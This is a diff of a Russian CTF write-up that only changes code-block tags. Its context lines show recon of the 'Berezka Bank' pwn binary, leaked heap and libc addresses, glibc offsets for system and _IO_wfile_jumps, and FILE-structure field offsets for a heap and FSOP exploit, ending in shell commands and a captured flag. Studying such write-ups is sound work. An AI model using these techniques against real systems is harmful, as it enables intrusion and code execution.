@@ -26,7 +26,7 @@
 
 Нам дан сервис `nc 89.108.127.99 8103` и архив. Состав архива:
 
-```
+```console
 $ unzip -l task_pwn_berezka.zip
 build_docker.sh        сборка и запуск docker-контейнера
 chall                  бинарь сервиса (не стрипнут)
@@ -38,14 +38,14 @@ libc.so.6              приложенный glibc
 
 Приложенные ld и libc отвечают на вопрос "какой glibc у цели" ещё до разведки:
 
-```
+```console
 $ strings libc.so.6 | grep 'GNU C Library'
 GNU C Library (Ubuntu GLIBC 2.44-1ubuntu2) stable release version 2.44.
 ```
 
 Защиты бинарника проверяются одним readelf, без спецтулов:
 
-```
+```console
 $ file chall
 chall: ELF 64-bit LSB pie executable, x86-64, ..., not stripped
 
@@ -66,7 +66,7 @@ $ readelf -W --dyn-syms chall | grep chk
 
 Подключаемся и смотрим интерфейс:
 
-```
+```console
 $ nc 89.108.127.99 8103
 ==========================================================
           Berezka Bank - Core Transaction Gateway
@@ -90,7 +90,7 @@ _Скриншот `recon.png` — добавить файл в папку тас
 
 Ошибочные строки из бинарника дают подсказки про лимиты:
 
-```
+```console
 $ strings chall | grep -E 'Max|quota|revoked'
 [-] Register limit reached! (Max 10 active slots)
 [-] Security quota exceeded: Max 5 revocations per session!
@@ -107,7 +107,7 @@ $ strings chall | grep -E 'Max|quota|revoked'
 
 Бинарь не стрипнут, имена функций на месте:
 
-```
+```console
 $ nm chall | grep ' T '
 00000000001180 T main
 00000000001750 T create_order
@@ -145,7 +145,7 @@ _Скриншот `fig1.png` — добавить файл в папку тас�
 
 Формат диалога с сервисом (пригодится дальше; в audit перед дампом идёт ANSI-сброс `\x1b[0m`, все числа вводятся строками через strtol):
 
-```
+```text
 create:  "1", далее "Order payload size: " (число), "Transaction details: " (size байт)
 revoke:  "2", далее "Order index: " (индекс), ответ "[*] Order #N revoked. Remaining quota: X/4"
 audit:   "3", далее "Order index: " (индекс), ответ "[*] Order #N audit dump: " и сырые байты
@@ -156,7 +156,7 @@ amend:   "4", далее "Order index: " (индекс), "Updated transaction de
 
 Локально сервис запускается под приложенными ld и libc (флаг в архиве - заглушка):
 
-```
+```console
 $ cd work
 $ ./ld-linux-x86-64.so.2 --library-path . ./chall
 ```
@@ -253,7 +253,7 @@ hex(B), hex(A), hex(H0)
 
 Результат (реальные значения одного запуска):
 
-```
+```text
 ('0x555557375730', '0x555557375640', '0x555557375020')
 ```
 
@@ -270,7 +270,7 @@ libc = fd - 0x218ac8
 hex(libc)
 ```
 
-```
+```text
 '0x7f1201b95000'
 ```
 
@@ -278,7 +278,7 @@ hex(libc)
 
 Смещения, нужные дальше, берутся из динамических символов libc:
 
-```
+```console
 $ readelf -W --dyn-syms libc.so.6 | grep -E 'system@@|_IO_2_1_stdout_@@|_IO_wfile_jumps@@'
 1066: 000000000005c5c0  ... FUNC ... system@@GLIBC_2.2.5
 1620: 0000000000219580  ... OBJECT ... _IO_2_1_stdout_@@GLIBC_2.2.5
@@ -352,7 +352,7 @@ tcache отдаёт FAKE, и 0xe0 байт пейлоада ложатся по�
 
 Откуда смещения полей FILE. 0x20 `_IO_write_base`, 0x28 `_IO_write_ptr`, 0x88 `_lock`, 0xa0 `_wide_data`, 0xc0 `_mode` - фиксированная раскладка `struct _IO_FILE` в glibc; 0xd8 - vtable из `_IO_FILE_plus` (FILE плюс указатель на jump-таблицу в конце). Проверяется прямо в заголовках glibc:
 
-```
+```console
 $ grep -n '_IO_write_base\|_IO_write_ptr\|_lock\|_wide_data\|_mode' \
       /usr/include/x86_64-linux-gnu/bits/types/struct_FILE.h
 58:  char *_IO_write_base;
@@ -390,7 +390,7 @@ io.recv(timeout=2)
 
 Локальный прогон:
 
-```
+```console
 echo PWNED; id; cat flag.txt
 PWNED
 uid=1001(z) gid=1001(z) groups=1001(z)
@@ -399,7 +399,7 @@ CFF365{FAKE_TEST_FLAG}
 
 На удалённом сервисе тот же набор шагов с `io = remote('89.108.127.99', 8103)` отработал в одной сессии без ретраев:
 
-```
+```text
 CTF365{b3r3zk4_b4nk_h0u53_0f_4ppl3_2_y0u_@re_c00l}
 ```
 
